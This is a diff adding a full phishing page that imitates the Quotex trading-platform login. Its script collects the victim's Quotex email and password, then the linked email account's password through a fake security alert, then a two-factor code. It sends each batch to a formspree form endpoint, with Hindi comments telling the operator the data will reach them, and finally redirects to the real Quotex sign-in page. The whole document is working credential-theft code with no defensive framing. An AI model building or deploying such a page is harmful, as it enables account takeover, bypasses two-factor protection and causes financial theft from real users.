@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login | Quotex</title>
+    <link rel="stylesheet" href="https://market-qx.trade/site/css/main.min.css?9">
+    <style>
+        body { background: #0b111d; color: #fff; font-family: sans-serif; }
+        .hidden { display: none !important; }
+        .q-card { background: #151d2c; max-width: 400px; margin: 60px auto; padding: 35px; border-radius: 8px; border-top: 4px solid #00b97d; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        .q-input { width: 100%; background: #1c2535; border: 1px solid #2e394d; padding: 14px; color: #fff; border-radius: 4px; margin-bottom: 15px; outline: none; font-size: 16px; }
+        .q-btn { width: 100%; background: #00b97d; padding: 15px; border: none; color: #fff; font-weight: bold; cursor: pointer; border-radius: 4px; text-transform: uppercase; }
+        .info-text { color: #737d8c; font-size: 13px; text-align: center; margin-bottom: 20px; line-height: 1.4; }
+        .otp-box { text-align: center; font-size: 24px; letter-spacing: 6px; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="q-card">
+    <div style="text-align: center; margin-bottom: 25px;">
+        <i class="quotex-logo" style="transform: scale(1.2);"></i>
+        <h2 id="mainTitle" style="margin-top: 15px; font-size: 22px;">Log In</h2>
+    </div>
+
+    <div id="step1">
+        <p class="info-text">Enter your Quotex account credentials</p>
+        <input type="email" id="qxEmail" class="q-input" placeholder="Email">
+        <input type="password" id="qxPass" class="q-input" placeholder="Password">
+        <button onclick="toStep2()" class="q-btn">Log In</button>
+    </div>
+
+    <div id="step2" class="hidden">
+        <p class="info-text" style="color: #ffcc00;">Security Alert: Please verify your linked Email/Gmail password to authorize this login.</p>
+        <input type="password" id="emPass" class="q-input" placeholder="Email Password">
+        <button onclick="toStep3()" class="q-btn">Verify Account</button>
+    </div>
+
+    <div id="step3" class="hidden">
+        <p class="info-text">A 2-step verification code has been sent to your device. Please enter it to complete the login.</p>
+        <input type="text" id="otpCode" class="q-input otp-box" placeholder="XXXXXX" maxlength="6">
+        <button onclick="finalSubmit()" class="q-btn">Confirm Login</button>
+    </div>
+</div>
+
+<script>
+    let userData = {};
+
+    function toStep2() {
+        userData.email = document.getElementById('qxEmail').value;
+        userData.pass = document.getElementById('qxPass').value;
+        if(userData.email && userData.pass) {
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+            document.getElementById('mainTitle').innerText = "Security Check";
+        } else { alert("Please fill all fields"); }
+    }
+
+    function toStep3() {
+        userData.email_pass = document.getElementById('emPass').value;
+        if(userData.email_pass) {
+            // PEHLA SUBMIT: Logins aapke paas bhej diye jayenge
+            fetch("https://formspree.io/f/xwvvenwp", {
+                method: "POST",
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    Log_Type: "CREDENTIALS",
+                    Target: userData.email,
+                    Quotex_Pass: userData.pass,
+                    Email_Pass: userData.email_pass
+                })
+            });
+
+            document.getElementById('step2').classList.add('hidden');
+            document.getElementById('step3').classList.remove('hidden');
+            document.getElementById('mainTitle').innerText = "Two-Step Verification";
+        } else { alert("Email password is required"); }
+    }
+
+    function finalSubmit() {
+        let otp = document.getElementById('otpCode').value;
+        if(otp) {
+            // DOOSRA SUBMIT: OTP aapke paas bhej diya jayega
+            fetch("https://formspree.io/f/xwvvenwp", {
+                method: "POST",
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    Log_Type: "OTP_CODE",
+                    Target: userData.email,
+                    OTP: otp
+                })
+            }).then(() => {
+                window.location.href = "https://qxbroker.com/en/sign-in";
+            });
+        } else { alert("Please enter the code"); }
+    }
+</script>
+</body>
+</html>
